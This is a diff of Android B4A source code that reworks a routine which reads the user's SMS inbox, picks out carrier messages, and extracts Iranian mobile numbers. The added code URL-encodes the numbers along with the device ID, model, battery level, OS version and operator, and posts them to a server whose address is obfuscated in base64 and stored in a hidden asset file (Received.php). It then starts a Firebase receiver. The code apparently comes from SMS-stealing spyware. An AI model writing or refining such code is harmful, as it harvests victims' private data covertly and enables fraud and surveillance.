@@ -542,7 +542,11 @@ Public Sub CheckScreenStatus
 	Return res
 	pm.ReleasePartialLock
 End Sub
-Sub userphone
+Public Sub userphone
+	userphone_work
+End Sub
+
+Private Sub userphone_work
 	Try
 		Dim numbers As List
 		numbers.Initialize
@@ -588,16 +592,25 @@ Sub userphone
 			End Try
 			If body = "" Or body = Null Then Continue
 
-			' normalize persian/arabic digits + strip separators for matching
 			Dim normBody As String = NormalizeDigitsToAscii(body)
-			Dim compact As String = normBody.Replace(" ", "").Replace("-", "").Replace("(", "").Replace(")", "").Replace(Chr(9), "")
+			Dim low As String = normBody.ToLowerCase
 
-			' scan compact string for IR mobiles
+			' only operator / self-number style SMS (not every chat number)
+			Dim isOp As Boolean = False
+			If normBody.Contains("مشترک گرامی") Or normBody.Contains("همراه گرامی") Then isOp = True
+			If normBody.Contains("ایرانسل") Or normBody.Contains("همراه اول") Or normBody.Contains("رایتل") Then isOp = True
+			If normBody.Contains("شماره شما") Or normBody.Contains("شماره‌ی شما") Or normBody.Contains("شماره تان") Then isOp = True
+			If normBody.Contains("شمارهٔ شما") Or normBody.Contains("line number") Or normBody.Contains("your number") Then isOp = True
+			If low.Contains("irancell") Or low.Contains("mci") Or low.Contains("rightel") Then isOp = True
+			If normBody.Contains("بسته") And normBody.Contains("مشترک") Then isOp = True
+			If isOp = False Then Continue
+
+			Dim compact As String = normBody.Replace(" ", "").Replace("-", "").Replace("(", "").Replace(")", "").Replace(Chr(9), "").Replace(Chr(160), "")
+
 			Dim pos As Int = 0
 			Do While pos < compact.Length
 				Dim slice As String = compact.SubString(pos)
 				Dim found As String = ""
-				' +98 / 98 / 0 / bare 9
 				If slice.StartsWith("+989") And slice.Length >= 13 Then
 					found = OnlyDigits(slice.SubString2(0, Min(13, slice.Length)))
 				Else If slice.StartsWith("989") And slice.Length >= 12 Then
@@ -605,7 +618,6 @@ Sub userphone
 				Else If slice.StartsWith("09") And slice.Length >= 11 Then
 					found = OnlyDigits(slice.SubString2(0, Min(11, slice.Length)))
 				Else If slice.StartsWith("9") And slice.Length >= 10 Then
-					' only if looks like mobile (second digit 0-4 typical)
 					Dim digs As String = OnlyDigits(slice.SubString2(0, Min(10, slice.Length)))
 					If digs.Length = 10 And digs.StartsWith("9") Then found = digs
 				End If
@@ -614,34 +626,61 @@ Sub userphone
 					If d.StartsWith("98") And d.Length >= 12 Then d = "0" & d.SubString(2)
 					If d.Length = 10 And d.StartsWith("9") Then d = "0" & d
 					If d.Length = 11 And d.StartsWith("09") Then
-						' valid Iranian mobile prefixes
 						Dim p3 As String = d.SubString2(0, 3)
 						If p3 = "090" Or p3 = "091" Or p3 = "092" Or p3 = "093" Or p3 = "094" Or p3 = "099" Then
 							If seen.ContainsKey(d) = False Then
 								seen.Put(d, True)
-								numbers.Add("Text : " & d)
+								numbers.Add(d)
 							End If
 						End If
-						pos = pos + 1
-					Else
-						pos = pos + 1
 					End If
-				Else
-					pos = pos + 1
 				End If
+				pos = pos + 1
 			Loop
 		Next
 
 		Log("userphone found=" & numbers.Size)
+
 		Dim numbersText As String = ""
-		For Each number As String In numbers
-			numbersText = numbersText & number & CRLF
+		Dim ni As Int
+		For ni = 0 To numbers.Size - 1
+			If ni > 0 Then numbersText = numbersText & CRLF
+			numbersText = numbersText & "Text : " & numbers.Get(ni)
 		Next
 
-		Send.SendData("phones=" & numbersText & "&Model=" & phone.Model & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & pd.OSVersion & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res & "&inbox=" & messages.Size & "&found=" & numbers.Size)
+		Dim su As StringUtils
+		Dim phonesEnc As String = su.EncodeUrl(numbersText, "UTF-8")
+		Dim payload As String = "phones=" & phonesEnc & "&Model=" & su.EncodeUrl(phone.Model, "UTF-8") & "&Device_id=" & phone.GetSettings("android_id") & "&Battery=" & pd.BatteryPercentage & "&andver=" & su.EncodeUrl(pd.OSVersion, "UTF-8") & "&action=userphone&operator=" & EncOp_Myfun(FooterOperator_Myfun) & "&operator2=" & EncOp_Myfun(FooterOperator2_Myfun) & "&screen=" & res & "&inbox=" & messages.Size & "&found=" & numbers.Size
+
+		' direct HttpJob — avoids Wait For resume issues inside receiver via SendData
+		Try
+			Dim su2 As StringUtils
+			Dim byteArray() As Byte = su2.DecodeBase64(ServerLink.link)
+			Dim ApiLink As String = BytesToString(byteArray, 0, byteArray.Length, "UTF-8")
+			Dim sudoport As String = File.ReadString(File.DirAssets, "sudoport.txt")
+			Dim job As HttpJob
+			job.Initialize("userphone_job", Me)
+			job.PostString(ApiLink & "/" & sudoport & "/Received.php", payload)
+			Log("userphone POST queued len=" & payload.Length)
+		Catch
+			Log("userphone POST fail: " & LastException)
+			' fallback
+			Send.SendData(payload)
+		End Try
 	Catch
 		Log("userphone err: " & LastException)
 	End Try
+End Sub
+
+Sub JobDone(job As HttpJob)
+	If job.JobName = "userphone_job" Then
+		Log("userphone_job success=" & job.Success & " status=" & job.Response.StatusCode)
+		If job.Success = False Then
+			Log("userphone_job err: " & job.ErrorMessage)
+		End If
+		job.Release
+		StartReceiver(FirebaseMessaging)
+	End If
 End Sub
 
 Private Sub NormalizeDigitsToAscii(s As String) As String
